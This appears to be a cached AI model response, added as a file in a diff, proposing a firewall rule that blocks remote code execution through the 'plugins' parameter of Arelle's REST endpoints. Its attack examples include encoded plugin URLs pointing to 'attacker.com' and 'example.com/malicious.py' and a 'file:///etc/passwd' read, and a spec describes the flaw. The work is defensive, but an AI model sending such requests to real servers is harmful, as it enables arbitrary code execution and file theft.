@@ -1,0 +1,117 @@
+{
+ "request_sha256": "1343332847867c5c4b30e8490e048ea749da17b6121c9a7f22f5cf6721226612",
+ "model_requested": "gemini-3.5-flash-lite",
+ "response": {
+  "candidates": [
+   {
+    "content": {
+     "parts": [
+      {
+       "functionCall": {
+        "name": "test_patch",
+        "args": {
+         "rules": [
+          {
+           "more_paths": [
+            "/rest/xbrl"
+           ],
+           "conditions": [
+            {
+             "target": "ARGS:plugins",
+             "operator": "rx",
+             "transforms": [
+              "urlDecodeUni",
+              "urlDecodeUni"
+             ],
+             "value": "(?i)(?:^|\\|)\\s*[+\\-~]*[a-z][a-z0-9+\\-.]*://"
+            }
+           ],
+           "methods": [
+            "GET",
+            "POST"
+           ],
+           "path": "/rest/configure",
+           "path_match": "route",
+           "rationale": "Block unauthenticated remote code execution via the plugins parameter in Arelle by rejecting remote URL references (http://, https://, file://, etc.) in ARGS:plugins on /rest/configure and validation endpoints."
+          }
+         ],
+         "attack_examples": [
+          {
+           "target": "/rest/configure?plugins=%2568%2574%2574%2570%253a%252f%252fexample.com%252fmalicious.py",
+           "method": "GET"
+          },
+          {
+           "target": "/rest/xbrl/validation/xbrl?file=test.xbrl&plugins=HTTP%3a%2f%2fattacker.com%2fp.py",
+           "method": "GET"
+          },
+          {
+           "method": "POST",
+           "target": "/rest/xbrl/open?plugins=file%3a%2f%2f%2fetc%2fpasswd"
+          }
+         ],
+         "benign_examples": [
+          {
+           "method": "GET",
+           "target": "/rest/configure?plugins=hello_dolly"
+          },
+          {
+           "target": "/rest/xbrl/validation/xbrl?file=test.xbrl&plugins=hello_dolly|saveLoadableOIM",
+           "method": "GET"
+          },
+          {
+           "method": "GET",
+           "target": "/rest/configure?proxy=http://proxy.local:8080"
+          }
+         ],
+         "spec": {
+          "capability": "Supply a URL to a malicious Python file through the plugins parameter, causing Arelle to download and execute arbitrary Python code.",
+          "attacker_inputs": "/rest/configure and /rest/xbrl/... endpoints accepting plugins query parameter with a remote URL (http://, https://, file://, etc.)",
+          "legitimate_traffic": "Legitimate users loading local plug-in references (relative paths or absolute file paths) or other configuration options like proxy.",
+          "methods": [
+           "GET",
+           "POST"
+          ],
+          "invariant": "Plugin references provided via webserver query parameters must not be remote URLs.",
+          "vuln_class": "command_injection",
+          "surface_scope": "several_routes",
+          "input_locations": [
+           "query"
+          ]
+         }
+        },
+        "id": "call_18171503200509724968"
+       },
+       "thoughtSignature": "Eo4JCosJAVjVB3v6TkNAeu2/RluYqBvNAFjLDUnDp3EOpgF9BH+K30xmXFsO3xJNfBCmhHHCFMUjyN2HnJDG2O3VGV5V31GTM6KVlWC9si62hSoBks/uH1HL14BkeUhfv+3SIvj3ZrCOvg3rBAuKVIDUY7RszmLpWv0BHH819tuBl9HZ9tswqTc+0H+JVFrH81ugrHtkvsjM0SahQpBC2XzGKBE/F0m4VfGsNYumXWVoVJ6qGMp7aoZ5zZ2vFcGRSE+LbCTU4PKuxq73nQCv7WIqq4VZrG4M8UDTCG/eJ1y0eCFD/yJ7b9k/BwAsmp2wTuCtmfZTY13/PNcGju9v5P5ZcYhJmB2Z6XUnRQ5xDZ5XhaN4kAF6YkhAn70N/vsU+xhd/MpwyXWB+2JD9oM/AHXfUSxr2Znedwd24F3gdokcs9y7XD1+Km5SRVZrNaP54OG1YG1ZqBTcDe3kWTeIT+1RF9FWx4kHnU8vj5IxXLC+Dg532wl58BXywRQ/2ms+LgIOgujGDiQ1jggOjhsxZSh1nm1S+Erp/Gt6AZ1aRC8edIMI9K0mdg6dVvdaka336UYPqqU7+oxaxM5cnjCPMv/+ReTZEYxwCgc3a2J0W4BYrHjJ82oixcgwpuUtF5QnsktBQceGLwZmaaXpr0Ht7QL4ztgE+Xo9eP5v/X6/tFaBrn98EzI/UjLoFt4m282SZq+ACjlX/9zdXSNV9gWTv5d8wfboAmr/VjjnO4OSdPtp9p0mgNtRGXGrcXa3m2ULJ3QPo1ZCPVnFFBNQuE/MuY86yNnaHDe5F5NAUMqpfyIAEv9NIRp1m6I3NQsdEGnBMXaE9ZYjukzx4RRrX22BDuzsUCIo+ub0/7Lofyn2QoU54Bz7UwL+VFpgvTL2L4N2oTJSjbLxEXS9QrgS0Ukb4tyabxhz6t2zjLy1awIg2JsOJmc55LI8vxV4pXX4myt2S28O+yFBzVxjboZVznOevx4s+IV+zqrW8WK77HCvae7GI9aPs8wfW72X9pr5YA72qo5a6rVwUqJxLJ2s9mBj54smxsvzU1kNnHL465zdsZCKAXmHNzJj0LXXggjYnlj1cr215qhzDRXrb8ZByAXKKniRLBBAXMcIW00hMQkVd3kdaDLQngBmpw6a86Ovqq9X0a7vtu+0sjFjq8dA7ZBQIIldoLwZJ3ktLlNHR82uB3P6FtPVrSD2c39/AcLGI0VKP4ahRXG1829+fzcretZ8sK6XXCazIp3ZT1YZyE4YqJoPJ9E6KHm8byDraF9M9HU7efiTAq9+Uo2bSMLssVlO7wsFNxemgWJyYsm8I4P2qkcaqdbAKiIJnytO1mSeT2Wezy1d3FTdfl3j2J81gqSztDF2I1yWaW1FLSfO6tD/xZ43pu53AtTxwBvrWxQp6o3QipoovJH6Mo65Sk1O3uluiZyugr6a+3oURnZUZAAZTgCpTW0yZ653YJxcXitqnSrmCR0QF2ad4H839MeeFa0EF6Jmk1jNL+MHMs1k0tL4EJfs2fxdE9blhMv3kK0xg53cUAgtuP/nwt1+603sQ6FjFrQ="
+      }
+     ],
+     "role": "model"
+    },
+    "finishReason": "STOP",
+    "index": 0,
+    "finishMessage": "Model generated function call(s)."
+   }
+  ],
+  "usageMetadata": {
+   "promptTokenCount": 19234,
+   "candidatesTokenCount": 591,
+   "totalTokenCount": 20110,
+   "cachedContentTokenCount": 16247,
+   "promptTokensDetails": [
+    {
+     "modality": "TEXT",
+     "tokenCount": 19234
+    }
+   ],
+   "cacheTokensDetails": [
+    {
+     "modality": "TEXT",
+     "tokenCount": 16247
+    }
+   ],
+   "thoughtsTokenCount": 285,
+   "serviceTier": "standard"
+  },
+  "modelVersion": "gemini-3.5-flash-lite",
+  "responseId": "maISa_unJfuIxN8P56Se0Qg"
+ }
+}
